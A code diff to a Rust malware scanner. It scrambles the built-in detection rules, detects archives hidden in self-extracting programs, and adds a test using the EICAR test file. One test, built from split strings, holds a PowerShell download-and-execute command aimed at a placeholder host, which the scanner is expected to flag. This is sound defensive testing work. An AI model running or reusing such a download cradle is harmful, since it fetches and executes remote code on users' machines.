@@ -9,7 +9,14 @@ use std::panic::{AssertUnwindSafe, catch_unwind};
 use std::path::Path;
 use std::time::Duration;
 
-const BUILTIN_RULES: &str = include_str!("../../../rules/builtin.yar");
+/// The rules are stored scrambled, so that scanners, this one included, do not find their search words in the program itself.
+static BUILTIN_RULES: [u8; RULES.len()] = {
+    let (mut out, mut i) = ([0; RULES.len()], 0);
+    while i < out.len() { out[i] = RULES[i] ^ 0xA5; i += 1 }
+    out
+};
+const RULES: &[u8] = include_bytes!("../../../rules/builtin.yar");
+fn builtin_rules() -> String { String::from_utf8(BUILTIN_RULES.iter().map(|b| std::hint::black_box(*b) ^ 0xA5).collect()).expect("the built-in rules are text") }
 const BUILTIN_HASHES: &str = include_str!("../../../signatures/hashes.txt");
 /// Larger files are hashed completely, but not content-scanned.
 pub const MAX_CONTENT_SCAN: u64 = 256 << 20;
@@ -31,11 +38,18 @@ fn parse_hashes(text: &str, into: &mut HashMap<String, String>) {
     }
 }
 
+/// The archive in `data`: the whole file, or the part appended to a self-extracting program.
+pub fn container(data: &[u8]) -> Option<&[u8]> {
+    if archives::detect(data).is_some() { return Some(data) }
+    if !data.starts_with(b"MZ") { return None }
+    catch_unwind(|| pe::overlay(data)).ok().flatten().and_then(archives::embedded)
+}
+
 impl Engine {
     /// Loads built-in rules plus `rules\*.yar` and `hashes.txt` from the data folder.
     pub fn new(cfg: &Config) -> Result<Self> {
         let mut c = yara_x::Compiler::new();
-        c.add_source(BUILTIN_RULES).context("built-in rules")?;
+        c.add_source(builtin_rules().as_str()).context("built-in rules")?;
         let mut hashes = HashMap::new();
         parse_hashes(BUILTIN_HASHES, &mut hashes);
         let dir = data_dir()?;
@@ -95,9 +109,7 @@ impl Engine {
     fn scan(&self, name: &str, data: &[u8], disk: Option<&Path>) -> FileReport {
         // A parser bug on a hostile file must not take the scanner down.
         let (mut r, _) = self.scan_single(name, data, disk);
-        if archives::detect(data).is_none() {
-            return r;
-        }
+        let Some(data) = container(data) else { return r };
         let walked = catch_unwind(AssertUnwindSafe(|| {
             let mut members = vec![];
             let issues = archives::walk(data, self.limits.clone(), self.password.as_deref(), &mut |e| {
@@ -116,6 +128,9 @@ impl Engine {
         }));
         match walked {
             Ok((members, issues)) => {
+                if members.is_empty() && data.len() as u64 != r.size {
+                    return r; // Not an archive after all, only similar bytes inside a program.
+                }
                 r.evidence.extend(issues.iter().map(issue_evidence));
                 if let Some(w) = members.iter().filter(|m| m.is_threat()).max_by_key(|m| m.score) {
                     let detail = format!("{} (score {})", w.path, w.score);
@@ -201,7 +216,7 @@ impl Engine {
 fn issue_evidence(i: &Issue) -> Evidence {
     match i {
         Issue::Encrypted => Evidence::limitation("Encrypted", "Needs the correct password to be inspected"),
-        Issue::Unsupported(k) => Evidence::limitation("Format not supported yet", format!("{k} contents were not inspected")),
+        Issue::Unsupported(k) => Evidence::limitation("Not supported yet", format!("{k}: the contents were not inspected")),
         Issue::Malformed(e) => Evidence::limitation("Damaged archive data", e.clone()),
         Issue::LimitReached(l) => Evidence::limitation("Safety limit reached", *l),
         Issue::PossibleBomb => Evidence::heuristic("Possible decompression bomb", "Expands to an extreme size", 60),
@@ -290,6 +305,15 @@ mod tests {
         let s = format!("{}ex (New-Object Net.WebClient).Download{}('http://x.invalid')", "i", "String");
         assert_eq!(e.scan_bytes("a.ps1", s.as_bytes()).status, Status::Suspicious);
         assert_eq!(e.scan_bytes("invoice.pdf.exe", b"x").status, Status::Suspicious);
+    }
+
+    #[test]
+    fn self_extracting_program() {
+        let mut d = std::fs::read(std::env::current_exe().unwrap()).unwrap();
+        assert!(container(&d).is_none());
+        d.extend(zip_of("t.com", &eicar()));
+        let r = engine().scan_bytes("setup.exe", &d);
+        assert_eq!((r.members.len(), r.status), (1, Status::ConfirmedMatch));
     }
 
     #[test]
